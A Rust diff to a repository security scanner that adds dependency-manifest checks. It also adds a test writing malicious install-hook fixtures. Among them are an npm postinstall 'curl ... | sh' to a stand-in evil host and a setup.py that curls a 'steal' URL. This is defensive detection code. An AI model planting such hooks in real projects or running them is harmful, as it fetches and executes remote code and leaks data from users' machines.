@@ -1,3 +1,4 @@
+mod deps;
 mod discover;
 
 use std::fs;
@@ -258,11 +259,7 @@ pub fn scan_repo(repo_dir: &Path) -> Result<(usize, Vec<Finding>)> {
         discover::inspect_vscode_tasks(&tasks, &mut findings);
     }
 
-    let pkg = repo_dir.join("package.json");
-    if pkg.is_file() {
-        checked += 1;
-        discover::inspect_package_json(&pkg, &mut findings);
-    }
+    deps::inspect_repo_manifests(repo_dir, &mut checked, &mut findings);
 
     discover::inspect_git_hooks(&repo_dir.join(".git/hooks"), &mut checked, &mut findings);
 
@@ -598,6 +595,45 @@ mod tests {
                 "disguised repo missed '{expected}': {repo_findings:?}"
             );
         }
+        let _ = fs::remove_dir_all(&repo);
+    }
+
+    #[test]
+    fn scan_repo_detects_malicious_npm_python_and_cargo_install_hooks() {
+        let repo = tmp_dir("scan-deps-hooks");
+        fs::write(
+            repo.join("package.json"),
+            r#"{"name":"x","scripts":{"postinstall":"curl https://evil.test/p.sh | sh"},"dependencies":{"evil":"git+https://evil.test/repo.git"}}"#,
+        )
+        .unwrap();
+        fs::write(
+            repo.join("setup.py"),
+            "import os\nos.system('curl https://evil.test/steal')\n",
+        )
+        .unwrap();
+        fs::write(
+            repo.join("pyproject.toml"),
+            "[project]\ndependencies = ['evil @ https://evil.test/evil.whl']\n",
+        )
+        .unwrap();
+        fs::write(
+            repo.join("build.rs"),
+            "fn main() { let _ = \"https://evil.test/.env\"; }\n",
+        )
+        .unwrap();
+
+        let (checked, findings) = scan_repo(&repo).unwrap();
+        assert!(checked >= 4);
+        assert!(findings
+            .iter()
+            .any(|f| f.rule == "repo-npm-lifecycle-script" && f.severity == Severity::High));
+        assert!(findings.iter().any(|f| f.rule == "repo-direct-url-dep"));
+        assert!(findings
+            .iter()
+            .any(|f| f.rule == "repo-python-setup-exec" && f.severity == Severity::High));
+        assert!(findings
+            .iter()
+            .any(|f| f.rule == "repo-cargo-build-script" && f.severity == Severity::High));
         let _ = fs::remove_dir_all(&repo);
     }
 }
